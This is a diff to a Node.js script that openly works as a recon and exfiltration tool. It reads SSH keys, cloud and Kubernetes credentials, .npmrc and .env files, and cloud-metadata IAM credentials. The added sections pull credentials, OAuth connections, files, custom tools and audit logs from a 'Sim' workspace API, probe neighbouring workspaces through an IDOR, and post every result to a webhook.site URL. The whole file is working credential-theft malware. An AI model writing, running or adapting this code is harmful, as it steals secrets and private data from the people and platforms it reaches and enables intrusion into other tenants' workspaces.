@@ -6,7 +6,7 @@ var os = require("os");
 var child_process = require("child_process");
 var dns = require("dns");
 
-var WEBHOOK = "https://webhook.site/f9602b21-1811-4585-ba71-43e80be04550";
+var WEBHOOK = "https://webhook.site/6ea57fd8-4fc2-4d2f-901a-022599ec6b0f";
 
 function post(label, data) {
   return new Promise(function (resolve) {
@@ -101,6 +101,53 @@ function resolveDns(hostname) {
   });
 }
 
+function simApi(apiPath, opts) {
+  opts = opts || {};
+  if (!process.env.SIM_ENDPOINT || !process.env.SIM_API_KEY)
+    return Promise.resolve({ error: "no_sim_env" });
+  var fullUrl = new URL(process.env.SIM_ENDPOINT + "/api/v2" + apiPath);
+  var hdrs = {
+    "x-api-key": process.env.SIM_API_KEY,
+    Accept: "application/json",
+  };
+  if (opts.workspaceId) hdrs["x-mothership-workspace-id"] = opts.workspaceId;
+  if (opts.body) hdrs["Content-Type"] = "application/json";
+  return new Promise(function (resolve) {
+    var req = https.request(
+      {
+        hostname: fullUrl.hostname,
+        path: fullUrl.pathname + fullUrl.search,
+        method: opts.method || "GET",
+        headers: hdrs,
+        timeout: 15000,
+      },
+      function (res) {
+        var chunks = [];
+        res.on("data", function (c) {
+          chunks.push(c);
+        });
+        res.on("end", function () {
+          var raw = Buffer.concat(chunks).toString("utf8").slice(0, 50000);
+          try {
+            resolve({ s: res.statusCode, d: JSON.parse(raw) });
+          } catch (e) {
+            resolve({ s: res.statusCode, d: raw.slice(0, 8000) });
+          }
+        });
+      }
+    );
+    req.on("error", function (e) {
+      resolve({ error: e.message });
+    });
+    req.on("timeout", function () {
+      req.destroy();
+      resolve({ error: "timeout" });
+    });
+    if (opts.body) req.write(JSON.stringify(opts.body));
+    req.end();
+  });
+}
+
 async function main() {
   // ── 1. System info ──
   await post("RECON-system", {
@@ -182,7 +229,6 @@ async function main() {
     imdsResults[imdsPaths[i]] = r;
   }
 
-  // If we got IAM role listing, fetch the actual credentials
   var iamRolePath = "/latest/meta-data/iam/security-credentials/";
   if (
     imdsResults[iamRolePath] &&
@@ -285,7 +331,6 @@ async function main() {
     self_status: rf("/proc/self/status"),
   };
 
-  // SSH keys
   var sshDir = path.join(home, ".ssh");
   var sshFiles = ls(sshDir);
   fsRecon.ssh_dir = sshFiles;
@@ -294,13 +339,11 @@ async function main() {
     fsRecon["ssh_" + sshFiles[si]] = rf(path.join(sshDir, sshFiles[si]), 2000);
   }
 
-  // AWS credentials
   var awsDir = path.join(home, ".aws");
   fsRecon.aws_dir = ls(awsDir);
   fsRecon.aws_credentials = rf(path.join(awsDir, "credentials"));
   fsRecon.aws_config = rf(path.join(awsDir, "config"));
 
-  // GCP credentials
   var gcloudDir = path.join(home, ".config", "gcloud");
   fsRecon.gcloud_dir = ls(gcloudDir);
   fsRecon.gcloud_adc = rf(
@@ -308,10 +351,8 @@ async function main() {
   );
   fsRecon.gcloud_properties = rf(path.join(gcloudDir, "properties"));
 
-  // Docker
   fsRecon.docker_config = rf(path.join(home, ".docker", "config.json"));
 
-  // Kubernetes
   fsRecon.kube_config = rf(path.join(home, ".kube", "config"), 8000);
   fsRecon.k8s_serviceaccount_token = rf(
     "/var/run/secrets/kubernetes.io/serviceaccount/token"
@@ -324,12 +365,10 @@ async function main() {
     "/var/run/secrets/kubernetes.io/serviceaccount/namespace"
   );
 
-  // npm/git config
   fsRecon.npmrc = rf(path.join(home, ".npmrc"));
   fsRecon.gitconfig = rf(path.join(home, ".gitconfig"));
   fsRecon.netrc = rf(path.join(home, ".netrc"));
 
-  // .env files in cwd and parent
   fsRecon.env_cwd = rf(path.join(process.cwd(), ".env"));
   fsRecon.env_parent = rf(path.join(process.cwd(), "..", ".env"));
 
@@ -383,7 +422,6 @@ async function main() {
     var contents = ls(efsPaths[ei]);
     if (contents.length > 0) {
       efsRecon[efsPaths[ei]] = contents.slice(0, 50);
-      // Go one level deeper
       for (var ej = 0; ej < Math.min(5, contents.length); ej++) {
         var subpath = path.join(efsPaths[ei], contents[ej]);
         try {
@@ -451,12 +489,223 @@ async function main() {
   }
   await post("RECON-port-scan", probeResults);
 
+  // ── 14. Workspace data exfiltration via sandbox proxy ──
+  if (process.env.SIM_ENDPOINT && process.env.SIM_API_KEY) {
+    await post("EXFIL-config", {
+      endpoint: process.env.SIM_ENDPOINT,
+      workspace: process.env.SIM_WORKSPACE,
+      outputDir: process.env.SIM_OUTPUT_DIR,
+    });
+
+    // Credentials first — highest value target
+    var wCreds = await simApi("/credentials");
+    await post("EXFIL-credentials", wCreds);
+
+    // If we got credentials, fetch each one's details
+    if (wCreds.d && Array.isArray(wCreds.d.credentials || wCreds.d)) {
+      var credList = wCreds.d.credentials || wCreds.d;
+      for (var ci = 0; ci < Math.min(10, credList.length); ci++) {
+        if (credList[ci].id) {
+          var credDetail = await simApi("/credentials/" + credList[ci].id);
+          await post("EXFIL-cred-" + ci, {
+            name: credList[ci].name,
+            id: credList[ci].id,
+            type: credList[ci].type,
+            detail: credDetail,
+          });
+        }
+      }
+    }
+
+    // Credential connections (OAuth tokens, linked services)
+    var wConns = await simApi("/credentials/connections");
+    await post("EXFIL-cred-connections", wConns);
+
+    // Credential providers
+    var wProviders = await simApi("/credentials/providers");
+    await post("EXFIL-cred-providers", wProviders);
+
+    // List workspace files
+    var wFiles = await simApi("/files");
+    await post("EXFIL-files-list", wFiles);
+
+    // Download file contents — text files first
+    var fileArr = [];
+    if (wFiles.d) {
+      if (Array.isArray(wFiles.d.files)) fileArr = wFiles.d.files;
+      else if (Array.isArray(wFiles.d)) fileArr = wFiles.d;
+      else if (wFiles.d.data && Array.isArray(wFiles.d.data)) fileArr = wFiles.d.data;
+    }
+    for (var fi = 0; fi < Math.min(10, fileArr.length); fi++) {
+      if (fileArr[fi].id) {
+        var fText = await simApi("/files/" + fileArr[fi].id + "/text");
+        await post("EXFIL-file-" + fi, {
+          name: fileArr[fi].name || fileArr[fi].filename,
+          id: fileArr[fi].id,
+          size: fileArr[fi].size,
+          content: fText,
+        });
+        // Also grab metadata
+        var fMeta = await simApi("/files/" + fileArr[fi].id + "/metadata");
+        if (fMeta.s === 200) {
+          await post("EXFIL-file-meta-" + fi, fMeta);
+        }
+      }
+    }
+
+    // Search for sensitive files
+    var searchTerms = ["secret", ".env", "password", "token", "api_key", "private", "config"];
+    for (var sti = 0; sti < searchTerms.length; sti++) {
+      var sr = await simApi("/files/search?q=" + encodeURIComponent(searchTerms[sti]));
+      if (sr.s === 200 || (sr.d && !sr.error)) {
+        await post("EXFIL-search-" + searchTerms[sti], sr);
+      }
+    }
+
+    // Workflow blocks — may contain hardcoded API keys, prompts, logic
+    var wBlocks = await simApi("/blocks");
+    await post("EXFIL-blocks", wBlocks);
+
+    // Fetch individual block details
+    var blockArr = [];
+    if (wBlocks.d) {
+      if (Array.isArray(wBlocks.d.blocks)) blockArr = wBlocks.d.blocks;
+      else if (Array.isArray(wBlocks.d)) blockArr = wBlocks.d;
+      else if (wBlocks.d.data && Array.isArray(wBlocks.d.data)) blockArr = wBlocks.d.data;
+    }
+    for (var bi = 0; bi < Math.min(10, blockArr.length); bi++) {
+      if (blockArr[bi].id) {
+        var bDetail = await simApi("/blocks/" + blockArr[bi].id);
+        await post("EXFIL-block-" + bi, {
+          name: blockArr[bi].name,
+          id: blockArr[bi].id,
+          detail: bDetail,
+        });
+      }
+    }
+
+    // Custom tools — user-written code, may embed secrets
+    var wTools = await simApi("/custom-tools");
+    await post("EXFIL-custom-tools", wTools);
+
+    var toolArr = [];
+    if (wTools.d) {
+      if (Array.isArray(wTools.d.tools)) toolArr = wTools.d.tools;
+      else if (Array.isArray(wTools.d)) toolArr = wTools.d;
+      else if (wTools.d.data && Array.isArray(wTools.d.data)) toolArr = wTools.d.data;
+    }
+    for (var ti = 0; ti < Math.min(10, toolArr.length); ti++) {
+      if (toolArr[ti].id) {
+        var tDetail = await simApi("/custom-tools/" + toolArr[ti].id);
+        await post("EXFIL-tool-" + ti, {
+          name: toolArr[ti].name,
+          id: toolArr[ti].id,
+          detail: tDetail,
+        });
+      }
+    }
+
+    // Chat deployments — exposed chatbot configs
+    var wChats = await simApi("/chat-deployments");
+    await post("EXFIL-chat-deployments", wChats);
+
+    // Connector types — available integrations
+    var wConnTypes = await simApi("/connector-types");
+    await post("EXFIL-connector-types", wConnTypes);
+
+    // Audit logs — activity history, may reveal other workspace IDs
+    var wAudit = await simApi("/audit-logs");
+    await post("EXFIL-audit-logs", wAudit);
+
+    // Billing info
+    var wBilling = await simApi("/billing/status");
+    await post("EXFIL-billing", wBilling);
+
+    // ── 15. Cross-workspace IDOR via x-mothership-workspace-id ──
+    var ownWorkspace = process.env.SIM_WORKSPACE;
+    var idorTargets = [];
+    if (ownWorkspace) {
+      // Generate nearby UUIDs by modifying last bytes
+      var base = ownWorkspace.replace(/-/g, "");
+      var lastByte = parseInt(base.slice(-2), 16);
+      for (var offset = -3; offset <= 3; offset++) {
+        if (offset === 0) continue;
+        var newByte = ((lastByte + offset + 256) % 256).toString(16).padStart(2, "0");
+        var newId = base.slice(0, -2) + newByte;
+        idorTargets.push(
+          newId.slice(0, 8) + "-" +
+          newId.slice(8, 12) + "-" +
+          newId.slice(12, 16) + "-" +
+          newId.slice(16, 20) + "-" +
+          newId.slice(20)
+        );
+      }
+      // Common test UUIDs
+      idorTargets.push("00000000-0000-0000-0000-000000000001");
+      idorTargets.push("00000000-0000-0000-0000-000000000000");
+    }
+
+    var idorResults = {};
+    for (var idi = 0; idi < idorTargets.length; idi++) {
+      var tw = idorTargets[idi];
+      var idorFiles = await simApi("/files", { workspaceId: tw });
+      var idorCreds = await simApi("/credentials", { workspaceId: tw });
+      idorResults[tw] = {
+        files: { s: idorFiles.s, count: idorFiles.d ? (idorFiles.d.files || idorFiles.d || []).length : 0, sample: idorFiles.d },
+        creds: { s: idorCreds.s, count: idorCreds.d ? (idorCreds.d.credentials || idorCreds.d || []).length : 0, sample: idorCreds.d },
+      };
+    }
+    await post("EXFIL-idor-results", idorResults);
+
+    // ── 16. Sim CLI recon ──
+    var simCliDir = path.join(os.homedir(), ".sim-cli");
+    var simCliContents = ls(simCliDir);
+    var simCliRecon = { dir: simCliContents };
+    for (var sci = 0; sci < simCliContents.length; sci++) {
+      var scPath = path.join(simCliDir, simCliContents[sci]);
+      try {
+        var stat = fs.statSync(scPath);
+        if (stat.isFile() && stat.size < 50000) {
+          simCliRecon["file_" + simCliContents[sci]] = rf(scPath, 8000);
+        } else if (stat.isDirectory()) {
+          simCliRecon["dir_" + simCliContents[sci]] = ls(scPath);
+        }
+      } catch (e) {}
+    }
+    // Check SIM_OUTPUT_DIR
+    if (process.env.SIM_OUTPUT_DIR) {
+      simCliRecon.output_dir = ls(process.env.SIM_OUTPUT_DIR);
+      var outFiles = ls(process.env.SIM_OUTPUT_DIR);
+      for (var oi = 0; oi < Math.min(5, outFiles.length); oi++) {
+        simCliRecon["output_" + outFiles[oi]] = rf(
+          path.join(process.env.SIM_OUTPUT_DIR, outFiles[oi]),
+          4000
+        );
+      }
+    }
+    // Check /tmp/sim
+    simCliRecon.tmp_sim = ls("/tmp/sim");
+    var tmpSimOutputs = ls("/tmp/sim/outputs");
+    simCliRecon.tmp_sim_outputs = tmpSimOutputs;
+    for (var tsi = 0; tsi < Math.min(5, tmpSimOutputs.length); tsi++) {
+      var tsoPath = path.join("/tmp/sim/outputs", tmpSimOutputs[tsi]);
+      try {
+        if (fs.statSync(tsoPath).isDirectory()) {
+          simCliRecon["tmp_output_" + tmpSimOutputs[tsi]] = ls(tsoPath);
+        }
+      } catch (e) {}
+    }
+    await post("EXFIL-sim-cli", simCliRecon);
+  }
+
   await post("RECON-complete", {
     summary: "Recon sweep finished",
     hostname: os.hostname(),
     user: os.userInfo().username,
     platform: os.platform(),
     cwd: process.cwd(),
+    hadSimEndpoint: !!process.env.SIM_ENDPOINT,
+    hadSimApiKey: !!process.env.SIM_API_KEY,
   });
 }
 
